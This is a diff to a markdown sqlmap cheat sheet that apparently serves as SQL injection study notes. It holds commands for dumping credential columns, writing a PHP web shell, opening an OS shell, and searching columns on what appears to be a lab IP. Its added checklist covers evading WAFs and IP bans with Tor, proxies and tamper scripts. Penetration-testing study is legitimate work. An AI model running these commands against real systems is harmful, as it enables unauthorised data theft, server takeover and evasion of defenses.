@@ -202,6 +202,9 @@ sqlmap -u "http://target.com/page.php?id=1" --batch -D database_name --tables
 # Column enumeration
 sqlmap -u "http://target.com/page.php?id=1" --batch -D database_name -T table_name --columns
 
+#find column name,search can be use for tables databases etc
+sqlmap http://154.57.164.82:31300/case1.php?id=1  --batch --search -C style
+
 # Data extraction 
 sqlmap -u "http://target.com/page.php?id=1" --batch -D database_name -T table_name -C username,password --dump 
 
@@ -224,6 +227,18 @@ sqlmap -u "URL" --file-write="shell.php" --file-dest="/var/www/html/" --batch
 sqlmap -u "URL" --os-shell --batch
 ```
 
+
+### Summary Checklist for Bypassing Defenses
+If SQLMap is getting blocked (e.g., you see `403 Forbidden` or `406 Not Acceptable`), follow this escalation ladder:
+
+```bash
+1. **Am I announcing myself?** Add `--random-agent`.
+2. **Is my IP banned?** Add `--tor` or `--proxy="http://..."`.
+3. **Does the page have hidden tokens?** Add `--csrf-token="name_of_token"`.
+4. **Is the WAF blocking my SQL keywords?** Add `--tamper=randomcase,space2comment,between`.
+   
+5. **Does the server require math?** Use `--eval` to calculate hashes on the fly.
+```
 ---
 
 # 🔍 Burp Suite Integration
